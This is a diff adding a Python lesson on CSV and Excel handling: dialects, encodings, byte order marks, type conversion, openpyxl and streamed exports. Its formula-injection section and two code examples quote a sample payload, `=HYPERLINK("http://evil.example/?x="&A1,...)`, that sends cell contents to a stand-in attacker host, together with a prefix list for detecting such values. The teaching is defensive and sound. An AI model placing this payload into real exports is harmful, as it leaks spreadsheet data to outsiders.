@@ -305,4 +305,254 @@ print("1,000 levels:", len(json.loads(shallow)), "element")`, out: `RecursionErr
   cheat: ["Changed silently: int keys → text, tuple → list, namedtuple → list. Loud: `TypeError` for set, Decimal, datetime.","`json.dumps(x, default=f)`: f translates unknown types, at the end `raise TypeError`.","`json.loads(s, object_hook=f)` for each object, `object_pairs_hook` for duplicate keys, `parse_float=Decimal`.","Strict: `allow_nan=False`. Same text each time: `sort_keys=True, separators=(\",\", \":\")`.","Money as text or cents. IDs above 2⁵³ as text. Dates: ISO 8601 with offset.","Large: JSON Lines, `for line in f: json.loads(line)`. Several values: `raw_decode`.","Save: `dumps` first, temporary file, `os.replace`, UTF-8, version number.","From outside: limit the size, `except (ValueError, RecursionError)`, check the shape."],
 }),
 /* == end json-deep == */
+/* == csv-excel == */
+'csv-excel': lesson({
+  min: 26,
+  learn: ["Read CSV without `split`, and say why","Handle dialects, encodings and the byte order mark","Turn text columns into types and report bad rows by line","Protect people from formulas in exported files","Read and write Excel files with openpyxl","Choose between CSV, Excel and Parquet"],
+  met: ["Input", "Operation", "Result"],
+  boxes: [["file","The file","doc","text, or a zip"],["rules","Dialect","gear","separator, quotes"],["rows","Rows","list","dicts of text"],["person","The reader","user","opens it in Excel"]],
+  extra: {"mem":{"k":"chips","x":500,"y":300,"w":800,"l":"TRACE","c":[]}},
+  steps: [
+    { tag: "SETUP", n: "The most common format in the world", h: "Why is a comma not enough?", 
+      p: ["Accounting sends a list of customers. It looks harmless: a line per customer, a comma between the values. So `line.split(\",\")`, and done. It works until the first customer is called `Miller, Smith & Co`. Then all columns move by one, and the street stands where the town should be. Next month somebody saves the list with a German Excel, and there are semicolons instead of commas, and `ü` has become `Ã¼`.",
+          "CSV means “comma-separated values”, but it is less a format than a habit. There is a description, RFC 4180, but programs do as they please: other separators, other quotes, other encodings, with or without a header. The file does not say what applies. So this lesson is about three things: reading by the rules with the `csv` module, finding out what the rules are, and dealing with the program at which almost every CSV ends up, namely Excel."],
+      c: ["key","Never `split(\",\")`. A comma can stand inside a value."], on: ["file"], o: {"mem":{"l":"The most common format in the world","c":["7,\"Miller, Smith & Co\",Bonn","split: four pieces","csv: three values"],"hl":[2]}},
+      f: [["file","mem","good","split: four pieces"]], note: "for row in csv.reader(f): ...", m: ["7,\"Miller, Smith & Co\",Bonn","split: four pieces","csv: three values"] },
+    { tag: "CONCEPT", n: "Quotes and line breaks", h: "What are the rules inside a line?", 
+      p: ["If a value contains the separator, a quote or a line break, it stands in double quotes. A quote within it is doubled: `\"say \"\"hi\"\"\"` means `say \"hi\"`. And because a line break is allowed in a value, a row is not the same as a line of the file. That is why `for line in f` with your own splitting can never be right, and why `wc -l` counts wrongly. The `csv` module knows all this, in both directions.",
+          "Open the file with `newline=\"\"`, for reading and for writing. The module looks after the line ends itself, and writes `\\r\\n`, as the RFC says. Without `newline=\"\"`, Windows makes `\\r\\r\\n` of it, and there is an empty row after each row. This is probably the most frequently asked question about the module. When reading, line breaks within values would be changed. The writer sets quotes only where necessary; `None` becomes an empty value and is no longer distinguishable from an empty text."],
+      c: ["warn","Always `open(…, newline=\"\")`. Otherwise there are empty rows on Windows."], bad: ["rules"], o: {"mem":{"l":"Quotes and line breaks","c":["a value with a line break","in quotes, over two lines","one row"],"hl":[2]}},
+      f: [["rules","mem","bad","in quotes, over two lines"]], note: "with open(path, newline=\"\", encoding=\"utf-8\") as f:", m: ["a value with a line break","in quotes, over two lines","one row"] },
+    { tag: "SOLUTION", n: "Rows with names", h: "How do you avoid row[7]?", 
+      p: ["`csv.DictReader(f)` takes the first row as names and gives a dictionary for each further one. `row[\"town\"]` is readable and survives when somebody adds a column in the middle. Look at the ends: if a row is too short, the missing values are `None`; if it is too long, the rest lies as a list under the key `None`. Both mean that something is wrong, and both happen without an error. Empty lines are skipped.",
+          "For writing there is `DictWriter(f, fieldnames=[…])` with `writeheader()`. An unknown key raises a ValueError, which protects you from typing errors; `extrasaction=\"ignore\"` turns it off if you want only a selection. Check the header before you read the rows: are all needed columns there? People write `Town ` with a blank or `TOWN`. So clean the names once, `name.strip().lower()`, and report missing ones immediately with their names, not with a KeyError in row 5,000."],
+      c: ["key","`DictReader` for names. Check the header first. Key `None` = row too long, value `None` = too short."], on: ["rows"], o: {"mem":{"l":"Rows with names","c":["header id,town and row 1","DictReader","{\"id\": \"1\", \"town\": None}"],"hl":[2]}},
+      f: [["rows","mem","good","DictReader"]], note: "missing = {\"id\", \"town\"} - set(reader.fieldnames or ())", m: ["header id,town and row 1","DictReader","{\"id\": \"1\", \"town\": None}"] },
+    { tag: "PROBLEM", n: "Everything is text", h: "Where do the types come from?", 
+      p: ["CSV has no types. `\"5\" + \"5\"` is `\"55\"`, and `row[\"active\"]` with the value `\"False\"` counts as true, since it is a text that is not empty. So convert each column on purpose: `int`, `Decimal`, `date.fromisoformat`. The postcode `01067` and the telephone number stay text, though they look like numbers; whoever turns them into an `int` loses the zero at the front. pandas guesses types by itself, and does exactly this, unless you say `dtype=str`.",
+          "One bad row among ten thousand should not end the import, nor disappear silently. So collect: good rows into one list, mistakes with line number, column and reason into another. `reader.line_num` gives you the line in the file, also with line breaks in values. At the end decide: all or nothing, or import the good ones and send back the rest. Discuss this with the people who send the file, before the first import and not after it."],
+      c: ["key","Convert each column on purpose, collect errors with the line, and leave postcodes as text."], on: ["rows"], o: {"mem":{"l":"Everything is text","c":["01067 as int","1067","another town"],"hl":[2]}},
+      f: [["rows","mem","good","1067"]], note: "errors.append((reader.line_num, \"price\", \"abc\", \"not a number\"))", m: ["01067 as int","1067","another town"] },
+    { tag: "CONCEPT", n: "Dialects", h: "What if there are semicolons?", 
+      p: ["In countries that write numbers as `3,50`, the comma is taken, so Excel uses the semicolon there. Others use the tabulator. A set of such rules is called a dialect: `delimiter`, `quotechar`, `doublequote`, `escapechar`, `lineterminator`. You hand them over directly, `csv.reader(f, delimiter=\";\")`, or register them under a name. Built in are `excel`, `excel-tab` and `unix`.",
+          "`csv.Sniffer().sniff(sample)` guesses the separator from a sample. It is handy for a tool in which a person sees the result, and risky for an import at night: with few rows, or many commas in the texts, it guesses wrongly or raises an error. If you know the sender, write the dialect down. If you want to guess, limit it, `sniff(sample, delimiters=\";,\\t\")`, and then check whether the expected columns are there. Numbers need their own treatment: `\"1.234,50\"` is not a number for Python before you have changed it."],
+      c: ["key","Known sender: fixed dialect. Guess only with a check of the header afterwards."], on: ["rules"], o: {"mem":{"l":"Dialects","c":["id;price and 1;3,50","delimiter=\";\"","\"3,50\" → Decimal(\"3.50\")"],"hl":[2]}},
+      f: [["rules","mem","good","delimiter=\";\""]], note: "csv.reader(f, delimiter=\";\")", m: ["id;price and 1;3,50","delimiter=\";\"","\"3,50\" → Decimal(\"3.50\")"] },
+    { tag: "PROBLEM", n: "Strange letters", h: "Why does it say MÃ¼ller?", 
+      p: ["A CSV does not say in which encoding it was written. `MÃ¼ller` means: written as UTF-8, read as cp1252. A UnicodeDecodeError means the reverse: written by an old program in cp1252 and read as UTF-8. So always give an `encoding`, and never `errors=\"ignore\"`, since this deletes letters from the names of people without telling anybody. If you do not know it, try UTF-8 first: other encodings with umlauts are practically never valid UTF-8 by accident. After that cp1252.",
+          "And there is the byte order mark, BOM: three bytes at the start with which Excel marks UTF-8. If you read with `utf-8`, the first column is called `\\ufeffid`, and `row[\"id\"]` is a KeyError, although you see `id` in the output. `encoding=\"utf-8-sig\"` removes it if it is there. For writing it is the other way round: if people open your CSV by double click in Excel, write `utf-8-sig`, otherwise Excel often shows wrong umlauts."],
+      c: ["warn","KeyError 'id' although it stands there? Print `repr`: `'\\ufeffid'`. Read with `utf-8-sig`."], bad: ["file"], o: {"mem":{"l":"Strange letters","c":["UTF-8 with BOM","read as utf-8: '\\ufeffid'","read as utf-8-sig: 'id'"],"hl":[2]}},
+      f: [["file","mem","bad","read as utf-8: '\\ufeffid'"]], note: "open(path, newline=\"\", encoding=\"utf-8-sig\")", m: ["UTF-8 with BOM","read as utf-8: '\\ufeffid'","read as utf-8-sig: 'id'"] },
+    { tag: "CASE", n: "What Excel does with your file", h: "Why are the numbers different afterwards?", 
+      p: ["Whoever opens a CSV by double click lets Excel guess. `01067` becomes 1067. A long number such as `4012345678901234567` becomes 4.01235E+18, and the last digits are gone, since Excel keeps only 15 of them. `3-4` or `MAR1` becomes a date; researchers renamed several genes for exactly this reason. If the person then saves, the damage is in the file, and it comes back to you.",
+          "You cannot prevent this with quotes: Excel ignores them when guessing. What helps is to send a real Excel file, in which a cell is marked as text, or to explain the import by “Data, from text”. And when you receive files back: check IDs against the database, and refuse what has become shorter. Never use names or numbers from such a file as a key without this check. It is no fault of the user, and an import that tells them kindly in which row something was changed saves everyone an afternoon."],
+      c: ["key","Excel guesses types. IDs and postcodes only survive in a real xlsx with text cells."], on: ["person"], o: {"mem":{"l":"What Excel does with your file","c":["01067 · 3-4 · 4012345678901234567","double click","1067 · 3 April · 4.01235E+18"],"hl":[2]}},
+      f: [["person","mem","good","double click"]], note: "cell.number_format = \"@\"   # text", m: ["01067 · 3-4 · 4012345678901234567","double click","1067 · 3 April · 4.01235E+18"] },
+    { tag: "PROBLEM", n: "Formula injection", h: "How does a name become an attack?", 
+      p: ["A stranger registers with the name `=HYPERLINK(\"http://evil.example/?x=\"&A1,\"click\")`. For your website this is only text. But at the end of the month somebody exports all users as CSV and opens them in Excel. There a cell that begins with `=` is a formula. It can lure people to a link and send contents of other cells along with it. With `+`, `-`, `@`, a tabulator or a carriage return at the start the same can happen.",
+          "This is called CSV injection or formula injection, and is one of the usual findings in a security test. The defence: put a `'` before such values on export, so that they are shown as text. This changes the data, so do it only in files for people, not for other programs. Negative numbers must be excepted if they are real numbers: check the type, not the text. In an xlsx, write the cell expressly as text. And quotes in the CSV do not help, because Excel removes them before it looks."],
+      c: ["warn","Text from strangers beginning with `= + - @` is a formula in Excel. Put a `'` before it."], bad: ["person"], o: {"mem":{"l":"Formula injection","c":["=HYPERLINK(…) as a name","CSV, opened in Excel","a formula runs"],"hl":[2]}},
+      f: [["person","mem","bad","CSV, opened in Excel"]], note: "if isinstance(v, str) and v.startswith((\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\")): v = \"'\" + v", m: ["=HYPERLINK(…) as a name","CSV, opened in Excel","a formula runs"] },
+    { tag: "CONCEPT", n: "Inside an xlsx", h: "What is an Excel file?", 
+      p: ["An `.xlsx` is a zip archive with XML files in it. Rename it, unpack it, and you see `xl/worksheets/sheet1.xml`. So `csv` cannot read it, and a text editor shows garbage. It has what CSV lacks: types, several sheets, formulas, formats, widths. The old `.xls` is something entirely different, a binary format. In Python `openpyxl` reads and writes xlsx, and pandas uses it inside for `read_excel`.",
+          "Cells have a value and a type: number, text, truth value, date, formula. A date is stored as a number, days since 1900, and only the format makes a date out of it. A formula contains two things: the text `=A1+B1`, and the result that Excel calculated last. openpyxl gives you one or the other, depending on `data_only`. It calculates nothing itself. So a file that you wrote with openpyxl contains no results until a real Excel has opened and saved it."],
+      c: ["key","xlsx = zip with XML, with types. openpyxl does not calculate formulas."], on: ["file"], o: {"mem":{"l":"Inside an xlsx","c":["=1+2 written by openpyxl","read with data_only=True","None"],"hl":[2]}},
+      f: [["file","mem","good","read with data_only=True"]], note: "zipfile.ZipFile(\"report.xlsx\").namelist()", m: ["=1+2 written by openpyxl","read with data_only=True","None"] },
+    { tag: "SOLUTION", n: "Excel with openpyxl", h: "How do you read and write it?", 
+      p: ["Reading: `wb = load_workbook(path, data_only=True)`, then `ws = wb[\"Orders\"]`, and `for row in ws.iter_rows(min_row=2, values_only=True)`. You get tuples with Python values, dates as `datetime`, empty cells as `None`. For large files `read_only=True` reads row by row and saves a lot of memory; close the workbook at the end. Expect human files: blank rows, a title above the header, merged cells, a sum at the bottom.",
+          "Writing: `wb = Workbook()`, `ws.append([...])` for each row, `wb.save(path)`. For many rows `Workbook(write_only=True)`. A few lines make a list into something people like: a bold header, `ws.freeze_panes = \"A2\"`, a filter with `ws.auto_filter.ref = ws.dimensions`, a sensible width. And beware: a text beginning with `=` automatically becomes a formula. With data from strangers set `cell.data_type = \"s\"` afterwards, then it stays text. More than 1,048,576 rows do not fit on a sheet."],
+      c: ["key","`iter_rows(values_only=True)` for reading, `append` for writing, `read_only` and `write_only` for large ones."], on: ["rows"], o: {"mem":{"l":"Excel with openpyxl","c":["\"=HYPERLINK(…)\" in append","automatically a formula","cell.data_type = \"s\": text"],"hl":[2]}},
+      f: [["rows","mem","good","automatically a formula"]], note: "for id_, town in ws.iter_rows(min_row=2, values_only=True): ...", m: ["\"=HYPERLINK(…)\" in append","automatically a formula","cell.data_type = \"s\": text"] },
+    { tag: "CASE", n: "Large files and downloads", h: "How do you export a million rows?", 
+      p: ["`csv.reader` reads row by row, so ten gigabytes are no problem, as long as you do not collect them in a list. For databases there is an even better way: PostgreSQL reads CSV itself with `COPY`, much faster than single INSERTs. A single value may have at most 131,072 characters, otherwise “field larger than field limit”; `csv.field_size_limit` raises this. Mostly the message means something else: a quote that was opened and never closed, which swallows the rest of the file.",
+          "For a download from a website, do not build the whole file in memory. Write each row into a small buffer, and send it immediately: in Django with `StreamingHttpResponse`, in FastAPI with `StreamingResponse`, both take a generator. Then the first bytes arrive at once, and the memory stays small. With very long exports a background job is better, which puts the file into a storage and sends a link. And set `Content-Disposition` with a file name, so that the browser saves it."],
+      c: ["key","Row by row, reading as well as sending. For the database `COPY`."], on: ["file"], o: {"mem":{"l":"Large files and downloads","c":["generator of rows","one row in the buffer","sent at once, little memory"],"hl":[2]}},
+      f: [["file","mem","good","one row in the buffer"]], note: "yield buffer.getvalue(); buffer.seek(0); buffer.truncate(0)", m: ["generator of rows","one row in the buffer","sent at once, little memory"] },
+    { tag: "THEORY", n: "CSV, Excel or Parquet?", h: "Which one do you offer?", 
+      p: ["CSV: everybody can read it, also in twenty years, with every tool. In return no types, no rules for encoding, large. Good for simple tables between different systems. Excel: for people who go on working with it, with types, several sheets and formats. In return slow, limited, and full of surprises. Parquet: for programs and analysis. It stores by column, compressed, with types, and reads only the columns you need; nobody can open it by double click.",
+          "Between two of your own programs, choose neither CSV nor Excel, if you can. JSON Lines keeps numbers, truth values and nesting; Parquet keeps everything a table needs. If it has to be CSV, write the rules down: UTF-8, comma, header, dates in ISO form, point in decimal numbers, how empty differs from missing. Five lines of agreement save weeks of guessing. And send a sample file along, with a comma, a quote, a line break and an umlaut in it."],
+      c: ["key","People: Excel. Everybody: CSV with written rules. Programs: Parquet or JSON Lines."], on: ["file"], o: {"mem":{"l":"CSV, Excel or Parquet?","c":["who opens it?","person · foreign system · own program","xlsx · csv · parquet"],"hl":[2]}},
+      f: [["file","mem","good","person · foreign system · own program"]], note: "rules: UTF-8, comma, header, 2026-05-01, 3.50", m: ["who opens it?","person · foreign system · own program","xlsx · csv · parquet"],
+      table: [["Format","Types","Good for"],["CSV","none","exchange with everybody"],["xlsx","yes","people"],["Parquet","yes, by column","analysis, large data"]] },
+    { tag: "INTERVIEW", n: "Asked in interviews", h: "“Build an import for customer lists.”", 
+      p: ["“Who sends the file, how often, how large? What happens with bad rows, all or nothing? May it be imported twice?” Then the way: fixed dialect with `utf-8-sig`, `DictReader`, check the header, convert each row, collect errors with line numbers. Good rows in blocks of a thousand into the database, in one transaction, with an upsert by customer number, so that a second import does no harm. At the end a report that a person understands: 9,950 imported, 50 refused, here is why.",
+          "Follow-ups you should expect: “Why not `split`?” Commas, quotes, line breaks. “A file of 5 GB?” Row by row, or `COPY` into a staging table and check there with SQL. “And the export?” Row by row, and protect against formulas. “Somebody uploads an xlsx with the ending .csv?” It begins with `PK`, since it is a zip; recognise it and say so kindly. Limit the size, for an xlsx also the unpacked one."],
+      c: ["key","Dialect, header, types per row, errors with lines, upsert, report."], on: ["rows"], o: {"mem":{"l":"Asked in interviews","c":["10,000 rows, 50 bad","collect errors","“line 17, price: not a number”"],"hl":[2]}},
+      f: [["rows","mem","good","collect errors"]], note: "INSERT … ON CONFLICT (customer_no) DO UPDATE", m: ["10,000 rows, 50 bad","collect errors","“line 17, price: not a number”"] },
+    { tag: "RECAP", n: "The rules", h: "What do you take along?", 
+      p: ["Read and write CSV files with the `csv` module, never with `split`. Always `newline=\"\"` and an `encoding`; `utf-8-sig` if Excel is involved. Names instead of numbers through `DictReader`, and check the header before the first row. Every value is text: convert on purpose, leave postcodes and IDs as they are, and collect errors with the line number.",
+          "On export for people, defuse values that begin with `=`, `+`, `-` or `@`. Excel guesses types and destroys long numbers; if this matters, send an xlsx with text cells. openpyxl reads and writes it but calculates nothing. Work row by row, also for downloads. And if you may choose: Excel for people, Parquet or JSON Lines for programs, CSV with written rules for everybody else. Test with a sample file that contains all difficult cases."],
+      c: ["key","`newline=\"\"`, encoding, header, types, line numbers, formulas."], on: ["file"], o: {"mem":{"l":"The rules","c":["test row","comma, quote, line break, umlaut, \"=1+1\", 007","there and back the same"],"hl":[2]}},
+      f: [["file","mem","good","comma, quote, line break, umlaut, \"=1+1\", 007"]], note: "open(path, \"w\", newline=\"\", encoding=\"utf-8-sig\")", m: ["test row","comma, quote, line break, umlaut, \"=1+1\", 007","there and back the same"],
+      table: [["Trouble","Remedy"],["empty rows on Windows","newline=\"\""],["\\ufeffid","utf-8-sig"],["01067 → 1067","keep as text"],["=HYPERLINK","' in front"]] },
+  ],
+  code: { title: 'PYTHON', name: "read_carefully.py", src: `import csv
+import io
+from decimal import Decimal, InvalidOperation
+
+line = '7,"Miller, Smith & Co","say ""hi"""'
+print("split:", len(line.split(",")), "pieces | csv:", next(csv.reader([line])))
+
+text = 'id,note\\r\\n1,"two\\r\\nlines"\\r\\n2,x\\r\\n'
+reader = csv.reader(io.StringIO(text, newline=""))
+print("rows:", [(reader.line_num, row) for row in reader])
+
+print("too short, too long:", list(csv.DictReader(["id,town", "1", "2,Bonn,extra", ""])))
+
+data = "id,town\\n1,Köln\\n".encode("utf-8-sig")
+for enc in ("cp1252", "utf-8", "utf-8-sig"):
+    row = next(csv.DictReader(io.StringIO(data.decode(enc), newline="")))
+    print(f"{enc:10}", row)
+
+FILE = """Id ;Town;Price
+1;Köln;1.234,50
+2;Bonn;abc
+01067;Dresden;3,00
+4;Rome
+"""
+
+def number(s):                                           # 1.234,50 → Decimal("1234.50")
+    try:
+        return Decimal(s.replace(".", "").replace(",", "."))
+    except InvalidOperation:
+        raise ValueError(f"{s!r} is not a number") from None
+
+def load(f, types, **dialect):
+    reader = csv.DictReader(f, **dialect)
+    reader.fieldnames = [n.strip().lower() for n in reader.fieldnames or ()]
+    if missing := types.keys() - set(reader.fieldnames):
+        raise ValueError(f"missing columns: {sorted(missing)}")
+    good, errors = [], []
+    for row in reader:
+        out = {}
+        for name, convert in types.items():
+            try:
+                if row[name] is None:
+                    raise ValueError("missing")
+                out[name] = convert(row[name])
+            except ValueError as e:
+                errors.append((reader.line_num, name, str(e)))
+        if len(out) == len(types):
+            good.append(out)
+    return good, errors
+
+good, errors = load(io.StringIO(FILE), {"id": str, "town": str, "price": number}, delimiter=";")
+for row in good:
+    print("good:", row)
+for e in errors:
+    print("line {}, {}: {}".format(*e))
+try:
+    load(io.StringIO(FILE), {"id": str, "email": str}, delimiter=";")
+except ValueError as e:
+    print(e)
+for sample in ("a;b\\n1;2,5\\n3;4,5\\n", FILE):
+    try:
+        print("sniffed:", repr(csv.Sniffer().sniff(sample, delimiters=";,\\t").delimiter))
+    except csv.Error as e:                               # the short row in our file is enough to confuse it
+        print("Sniffer:", e)`, out: `split: 4 pieces | csv: ['7', 'Miller, Smith & Co', 'say "hi"']
+rows: [(1, ['id', 'note']), (3, ['1', 'two\\r\\nlines']), (4, ['2', 'x'])]
+too short, too long: [{'id': '1', 'town': None}, {'id': '2', 'town': 'Bonn', None: ['extra']}]
+cp1252     {'ï»¿id': '1', 'town': 'KÃ¶ln'}
+utf-8      {'\\ufeffid': '1', 'town': 'Köln'}
+utf-8-sig  {'id': '1', 'town': 'Köln'}
+good: {'id': '1', 'town': 'Köln', 'price': Decimal('1234.50')}
+good: {'id': '01067', 'town': 'Dresden', 'price': Decimal('3.00')}
+line 3, price: 'abc' is not a number
+line 5, price: missing
+missing columns: ['email']
+sniffed: ';'
+Sniffer: Could not determine delimiter
+` },
+  codes: [{ title: 'PYTHON', name: "export_safely.py", src: `import csv
+import io
+
+def safe(v):                                             # only for files that people open
+    if isinstance(v, str) and v.startswith(("=", "+", "-", "@", "\\t", "\\r")):
+        return "'" + v
+    return v
+
+def export(rows, fields):
+    """Yield the file piece by piece: one row in memory."""
+    buffer = io.StringIO(newline="")
+    writer = csv.DictWriter(buffer, fields, extrasaction="ignore")
+    writer.writeheader()
+    first = True
+    for row in rows:
+        writer.writerow({k: safe(row.get(k)) for k in fields})
+        yield buffer.getvalue().encode("utf-8-sig" if first else "utf-8")
+        first = False
+        buffer.seek(0)
+        buffer.truncate(0)
+    if first:                                            # no rows: only the header
+        yield buffer.getvalue().encode("utf-8-sig")
+
+users = [
+    {"id": 1, "name": "Ann, Miller", "balance": -5, "password": "secret"},
+    {"id": 2, "name": '=HYPERLINK("http://evil.example/?x="&A1,"click")', "balance": 3.5},
+    {"id": 3, "name": "two\\nlines", "balance": None},
+]
+pieces = list(export(users, ["id", "name", "balance"]))
+print("pieces:", len(pieces), "| starts with a BOM:", pieces[0][:3])
+for piece in pieces:
+    print(piece)
+
+back = list(csv.DictReader(io.StringIO(b"".join(pieces).decode("utf-8-sig"), newline="")))
+print("read again:", back[0], back[2])
+try:
+    csv.DictWriter(io.StringIO(), ["id"]).writerow({"id": 1, "nmae": "typing error"})
+except ValueError as e:
+    print("ValueError:", e)
+try:
+    list(csv.reader(io.StringIO('1,"never closed\\n' + "2,x\\n" * 50_000)))
+except csv.Error as e:
+    print("an open quote swallows the file:", e)`, out: `pieces: 3 | starts with a BOM: b'\\xef\\xbb\\xbf'
+b'\\xef\\xbb\\xbfid,name,balance\\r\\n1,"Ann, Miller",-5\\r\\n'
+b'2,"\\'=HYPERLINK(""http://evil.example/?x=""&A1,""click"")",3.5\\r\\n'
+b'3,"two\\nlines",\\r\\n'
+read again: {'id': '1', 'name': 'Ann, Miller', 'balance': '-5'} {'id': '3', 'name': 'two\\nlines', 'balance': ''}
+ValueError: dict contains fields not in fieldnames: 'nmae'
+an open quote swallows the file: field larger than field limit (131072)
+` }, { title: 'PYTHON', name: "excel.py", lib: "openpyxl", src: `import io
+import zipfile
+from datetime import date, datetime
+from openpyxl import Workbook, load_workbook
+from openpyxl.styles import Font
+
+wb = Workbook()
+ws = wb.active
+ws.title = "Orders"
+ws.append(["id", "name", "day", "price", "with tax"])
+for id_, name, day, price in [("01067", "Ann", date(2026, 5, 1), 10.0), ("2", '=HYPERLINK("http://evil.example")', date(2026, 5, 2), 20.0)]:
+    ws.append([id_, name, day, price, f"=D{ws.max_row + 1}*1.19"])
+    ws.cell(ws.max_row, 2).data_type = "s"               # text from strangers is never a formula
+for cell in ws[1]:
+    cell.font = Font(bold=True)
+ws.freeze_panes = "A2"
+ws.auto_filter.ref = ws.dimensions
+file = io.BytesIO()
+wb.save(file)
+
+print("starts with:", file.getvalue()[:2], "| inside:", [n for n in zipfile.ZipFile(file).namelist() if "sheet" in n])
+for data_only in (False, True):
+    ws = load_workbook(file, data_only=data_only)["Orders"]
+    print("data_only =", data_only)
+    for row in ws.iter_rows(min_row=2, values_only=True):
+        print("  ", [v.date().isoformat() if isinstance(v, datetime) else v for v in row])
+print("types:", [c.data_type for c in load_workbook(file)["Orders"][3]], "(s text, d date, n number, f formula)")
+big = load_workbook(file, read_only=True)                # row by row, for large files
+print("sum:", sum(r[3] for r in big["Orders"].iter_rows(min_row=2, values_only=True)))
+big.close()`, out: `starts with: b'PK' | inside: ['xl/worksheets/sheet1.xml']
+data_only = False
+   ['01067', 'Ann', '2026-05-01', 10, '=D2*1.19']
+   ['2', '=HYPERLINK("http://evil.example")', '2026-05-02', 20, '=D3*1.19']
+data_only = True
+   ['01067', 'Ann', '2026-05-01', 10, None]
+   ['2', '=HYPERLINK("http://evil.example")', '2026-05-02', 20, None]
+types: ['s', 's', 'd', 'n', 'f'] (s text, d date, n number, f formula)
+sum: 30
+` }],
+  quiz: [["On Windows your CSV has an empty row after each row. Why?",["The data contains empty rows","`newline=\"\"` is missing in `open`","Excel adds them"],1,"The module writes \\r\\n itself, and without newline=\"\" Windows makes \\r\\r\\n of it."],["The output shows the column `id`, but `row[\"id\"]` is a KeyError. What is it?",["A byte order mark: the name is '\\ufeffid'","The column is empty","`DictReader` is broken"],0,"Read with `utf-8-sig`, and the mark is gone."],["You wrote `=A1+B1` with openpyxl and read it with `data_only=True`. What do you get?",["The sum","The formula as text","None"],2,"openpyxl does not calculate. The result is only there after Excel has saved the file."]],
+  cheat: ["`with open(p, newline=\"\", encoding=\"utf-8-sig\") as f: for row in csv.DictReader(f): …`","Rules: quotes around values with separator, quote or line break; a quote inside is doubled.","DictReader: value `None` = row too short, key `None` = row too long. `reader.line_num` = line of the file.","Everything is text: `int`, `Decimal`, `date.fromisoformat` on purpose. Postcodes and IDs stay text.","Semicolon: `delimiter=\";\"`. Guess: `csv.Sniffer().sniff(sample, delimiters=\";,\\t\")`, then check the header.","Export for people: `'` before `= + - @`, `utf-8-sig`, row by row.","openpyxl: `load_workbook(p, data_only=True)`, `ws.iter_rows(min_row=2, values_only=True)`, `ws.append(row)`.","Large: `read_only=True`, `write_only=True`; database: `COPY`. Programs: Parquet, JSON Lines."],
+}),
+/* == end csv-excel == */
 };
